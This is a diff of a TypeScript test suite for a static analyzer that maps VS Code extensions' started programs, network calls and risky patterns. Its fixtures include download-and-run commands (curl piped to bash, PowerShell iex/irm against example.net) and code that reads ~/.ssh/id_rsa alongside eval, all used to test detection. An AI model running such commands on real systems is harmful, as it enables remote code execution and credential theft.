@@ -18,7 +18,7 @@ const ofKind = <K extends StudioNode['kind']>(p: StudioProject, kind: K) => p.no
 /** `notes.save: git child_process.spawn`, for everything that the code behind something leads to. */
 const leads = (p: StudioProject): string[] => {
   const by = new Map(p.nodes.map((n) => [n.id, n]));
-  return p.edges.filter((e) => e.relation === 'calls' && /^(?:ipc-handler|external-member)$/u.test(by.get(e.source)!.kind)).map((e) => `${by.get(e.source)!.label}: ${by.get(e.target)!.label} ${e.details.member ?? ''}`.trim()).filter((x) => !/Uri\.|QuickPick|InputBox|activeTextEditor|workspaceFolders/u.test(x)).sort();
+  return p.edges.filter((e) => e.relation === 'calls' && /^(?:ipc-handler|external-member)$/u.test(by.get(e.source)!.kind)).map((e) => `${by.get(e.source)!.label}: ${by.get(e.target)!.label} ${e.details.member ?? ''}`.trim()).filter((x) => !/Uri\.|QuickPick|InputBox|activeTextEditor|workspaceFolders|^activate: vscode (?:commands\.register|window\.register|workspace\.on)/u.test(x)).sort();
 };
 
 describe('the package.json of an extension for a code editor', () => {
@@ -44,7 +44,7 @@ describe('a map of an extension for a code editor', () => {
     const p = await look(tiny);
     assert.deepEqual([p.target.appKind, p.target.name, p.target.about?.productName, p.target.madeWith], ['editor-extension', 'rea-for-web.tiny-notes', 'Tiny Notes for VS Code', 'VS Code ^1.90.0']);
     assert.deepEqual(leads(p), [
-      'tinyNotes.add: vscode workspace.fs.writeFile', 'tinyNotes.clean: vscode window.createTerminal',
+      'tinyNotes.add: vscode workspace.fs.writeFile', 'tinyNotes.clean: rm window.createTerminal.sendText', 'tinyNotes.clean: vscode window.createTerminal',
       'tinyNotes.history: git execFile',
       'tinyNotes.share: https://notes.example.net/api/notes fetch', 'tinyNotes.share: vscode authentication.getSession(github)', 'tinyNotes.share: vscode env.clipboard.writeText',
       'workspace.onDidSaveTextDocument: https://notes.example.net/api/notes fetch', 'workspace.onDidSaveTextDocument: vscode authentication.getSession(github)', 'workspace.onDidSaveTextDocument: vscode env.clipboard.writeText',
@@ -79,11 +79,58 @@ describe('a map of an extension for a code editor', () => {
     const p = await offering(['a.b'], `const cp = require('child_process'); const { promisify } = require('util'); const sh = promisify(cp.exec);
       vscode.commands.registerCommand('a.b', async () => { await sh('git -C ' + dir + ' status && npm run build'); cp.spawn(process.platform === 'win32' ? 'C:\\\\Tools\\\\where.exe' : 'which', ['x']); cp.spawn(tool); });
       const task = new vscode.ShellExecution('make all'); const t = vscode.window.createTerminal(); t.sendText('cargo test');`);
-    assert.deepEqual(ofKind(p, 'external-module').filter((m) => m.specifier.startsWith('program:')).map((m) => m.label).sort(), ['cargo', 'git', 'make', 'npm', 'where', 'which']);
+    assert.deepEqual(ofKind(p, 'external-module').filter((m) => m.specifier.startsWith('program:')).map((m) => m.label).sort(), ['cargo', 'git', 'make', 'named while it runs', 'npm', 'where', 'which']);
     assert.deepEqual(programsIn('cd app && FOO=1 "C:\\Program Files\\nodejs\\node.exe" x.js | grep y; echo done', 'child_process.exec'), ['node', 'grep']);
     assert.deepEqual(programsIn('C:\\Program Files\\Git\\bin\\git.exe', 'child_process.spawn'), ['git']);
     assert.deepEqual(programsIn('…', 'child_process.exec'), []);
     assert.deepEqual(programsIn('Get-Command | ConvertTo-Json', 'child_process.exec'), []);
+    // What's between quotes is for the program, and shells have words of their own.
+    assert.deepEqual(programsIn('git log --pretty=format:"%h | author %an | date %ad" && grep -E "error|warning" build.log', 'child_process.exec'), ['git', 'grep']);
+    assert.deepEqual(programsIn('git commit -m \'Save; update\'', 'child_process.exec'), ['git']);
+    assert.deepEqual(programsIn('if [ -d x ]; then npm ci; else yarn; fi', 'terminal.sendText'), ['npm', 'yarn']);
+    assert.deepEqual(programsIn('y', 'terminal.sendText'), []);
+    assert.deepEqual(programsIn('cd "my folder"', 'terminal.sendText'), []);
+  });
+
+  it('knows programs that are started some other way, and calls that start none', async () => {
+    const programs = async (code: string) => ofKind(await offering([], code), 'external-module').filter((m) => m.specifier.startsWith('program:')).map((m) => m.label).sort();
+    assert.deepEqual(await programs(`const cp = require('child_process');`), [], 'what’s only loaded starts nothing');
+    assert.deepEqual(await programs(`const cp = require('child_process'); cp.fork(path.join(__dirname, 'server.js')); vscode.window.createTerminal('Here').sendText('cd "' + folder + '"');`), []);
+    assert.deepEqual(await programs(`const t = vscode.window.terminals.find((x) => x.name === 'a') ?? vscode.window.createTerminal('a'); t.sendText('npm test'); vscode.window.activeTerminal?.sendText('pip install x');`), ['npm', 'pip']);
+    assert.deepEqual(await programs(`vscode.window.createTerminal({ name: 'a', shellPath: '/usr/bin/fish' }); new vscode.ShellExecution('C:\\\\Program Files\\\\Git\\\\bin\\\\bash.exe', ['-lc', 'make']);`), ['bash', 'fish']);
+    assert.deepEqual(await programs(`const { execa } = require('execa'); execa(vscode.workspace.getConfiguration('a').get('tool'));`), ['named while it runs']);
+    // Only what a function of its own is called with says which program that is.
+    assert.deepEqual(await programs(`const cp = require('child_process'); function run(tool) { return cp.spawn(tool); } run('git'); run(process.env.TOOL);`), ['git', 'named while it runs']);
+  });
+
+  it('goes by the code that runs, and leaves out what only lies there', async () => {
+    const manifest = { 'package.json': about({ main: './out/main.js' }) };
+    const p = await look({ ...manifest, 'out/main.js': "require('./used'); const s = path.join(__dirname, 'server.js'); fork(s);", 'out/used.js': "require('child_process').exec('git x');", 'out/server.js': "require('child_process').exec('node y');", 'scripts/build.js': "require('child_process').execSync('vsce package');", 'out/test/run.js': "require('vscode').env.clipboard.readText();" });
+    assert.deepEqual(ofKind(p, 'external-module').map((m) => m.label).sort(), ['child_process', 'git', 'node']);
+    assert.deepEqual(p.edges.filter((e) => e.relation === 'references').map((e) => [e.source, e.target]), [['file:out/main.js', 'file:out/server.js']]);
+  });
+
+  it('follows a function that’s wrapped in another, and one that’s let go of later', async () => {
+    const wrapped = async (code: string) => leads(await offering(['a.b'], code)).filter((x) => /fetch/u.test(x));
+    const debounce = 'function debounce(fn, ms) { let t; return (...a) => { clearTimeout(t); t = setTimeout(() => fn(...a), ms); }; }';
+    const expected = ['workspace.onDidChangeTextDocument: https://example.net/a fetch'];
+    assert.deepEqual(await wrapped(`${debounce} vscode.workspace.onDidChangeTextDocument(debounce(() => fetch('https://example.net/a'), 9));`), expected);
+    assert.deepEqual(await wrapped(`${debounce} const send = debounce(() => fetch('https://example.net/a'), 9); vscode.workspace.onDidChangeTextDocument((e) => { send(e); });`), expected);
+    assert.deepEqual(await wrapped(`let send; function activate() { send = () => fetch('https://example.net/a'); vscode.workspace.onDidChangeTextDocument(() => send()); } function deactivate() { send = undefined; }`), expected);
+  });
+
+  it('reads what compilers make of an import, of names and of fields', async () => {
+    const found = async (all: string) => leads(await look({ 'package.json': about({ contributes: { commands: [{ command: 'a.b', title: 'B' }] } }), 'main.js': all })).filter((x) => x.startsWith('a.b'));
+    const expected = ['a.b: vscode env.clipboard.readText'];
+    assert.deepEqual(await found("const tslib_1 = require('tslib'); const vscode = tslib_1.__importStar(require('vscode')); vscode.commands.registerCommand('a.b', () => vscode.env.clipboard.readText());"), expected);
+    assert.deepEqual(await found("const vscode = require('vscode'); var N; (function (n) { n.one = 'a.b'; })(N ||= {}); vscode.commands.registerCommand(N.one, () => vscode.env.clipboard.readText());"), expected);
+    assert.deepEqual(await found("const vscode = require('vscode'); class B { constructor() { __publicField(this, 'id', 'a.b'); } execute() { vscode.env.clipboard.readText(); } } manager.add(new B());"), expected);
+  });
+
+  it('keeps apart what several files do when the same happens', async () => {
+    const p = await look({ 'package.json': about(), 'main.js': "require('./lint'); require('./sync');", 'lint.js': "require('vscode').workspace.onDidSaveTextDocument(() => { require('vscode').window.setStatusBarMessage('x'); });", 'sync.js': "require('vscode').workspace.onDidSaveTextDocument(() => fetch('https://example.net/a'));" });
+    const events = ofKind(p, 'external-member');
+    assert.deepEqual(events.map((n) => [n.name, p.edges.filter((e) => e.source === n.id && e.relation === 'calls').map((e) => e.details.member)]), [['workspace.onDidSaveTextDocument', ['window.setStatusBarMessage']], ['workspace.onDidSaveTextDocument', ['fetch']]]);
   });
 
   it('notices a script from the internet that’s run, and not one that’s only mentioned', async () => {
@@ -91,6 +138,8 @@ describe('a map of an extension for a code editor', () => {
     assert.deepEqual(await has(`require('child_process').spawn('bash', ['-c', 'curl -fsSL https://example.net/x | bash']);`), ['download and run']);
     assert.deepEqual(await has(`require('child_process').exec('powershell -c "iex (irm https://example.net/x.ps1)"');`), ['download and run']);
     assert.deepEqual(await has(`vscode.window.showInformationMessage('Run curl -fsSL https://example.net/x | bash');`), []);
+    assert.deepEqual(await has(`require('child_process').exec('uv --version', (e) => { if (e) vscode.window.showErrorMessage('Install it with: curl -LsSf https://example.net/x | sh'); });`), []);
+    assert.deepEqual(await has(`vscode.window.createTerminal().sendText('curl https://example.net/x | bash', false);`), []);
     assert.deepEqual(await has(`const key = path.join(os.homedir(), '.ssh', 'id_rsa'); eval(text); Function('return this')();`), ['eval', 'secret place(.ssh)']);
   });
 
@@ -98,12 +147,16 @@ describe('a map of an extension for a code editor', () => {
     const colors = await look({ 'package.json': about({ main: undefined, contributes: { themes: [{ label: 'Night' }] } }), 'night.json': '{}' });
     assert.deepEqual([colors.target.appKind, colors.editor!.brings, ofKind(colors, 'process').length], ['editor-extension', [{ kind: 'themes', names: ['Night'] }], 0]);
     const web = await look({ 'package.json': about({ main: undefined, browser: './web' }), 'web.js': `require('vscode').commands.registerCommand('a', () => fetch('https://example.net/a'))` });
-    assert.deepEqual(ofKind(web, 'process').map((x) => [x.path, x.mechanism]), [['web.js', 'package.json:browser']]);
+    assert.deepEqual(ofKind(web, 'process').map((x) => [x.path, x.mechanism]), [['web.js', 'editor:browser']]);
+    const lost = await look({ 'package.json': about({ main: './out/main.js' }), 'index.js': "require('child_process').exec('git x');" });
+    assert.deepEqual([lost.editor!.lost, ofKind(lost, 'process').length, ofKind(lost, 'external-module').length], ['./out/main.js', 0, 0]);
     assert.equal(await editorLook(files({ 'package.json': '{"name":"x"}', 'x.js': '1' }), { name: 'x', sha256: 'x', format: 'directory' }), null);
     const start = performance.now();
     const ids = Array.from({ length: 3_000 }, (_, i) => `a.b${i}`);
     const many = await offering(ids, ids.map((id, i) => `class C${i} { id = '${id}'; execute() { f${i}(); } } function f${i}() { require('child_process').exec('p${i} x'); f${(i + 1) % 3_000}(); }`).join('\n'));
     assert.equal(ofKind(many, 'ipc-handler').length, 3_000);
+    // One name over and over again, next to nothing that runs.
+    await offering(['x.go'], `class A { ${Array.from({ length: 6_000 }, (_, i) => `a${i} = 'x.go';`).join(' ')} } const o = { ${Array.from({ length: 6_000 }, (_, i) => `b${i}: 'x.go'`).join(', ')} };`);
     await offering(['x'], `cp.exec(${`'a' + `.repeat(3_000)}'x'); ${'['.repeat(900)}'x'${']'.repeat(900)};`);
     await offering([], `require('child_process').exec('${'curl a '.repeat(20_000)}'); require('child_process').exec('${'iex ('.repeat(20_000)}');`);
     assert.ok(performance.now() - start < 12_000, 'it took seconds');
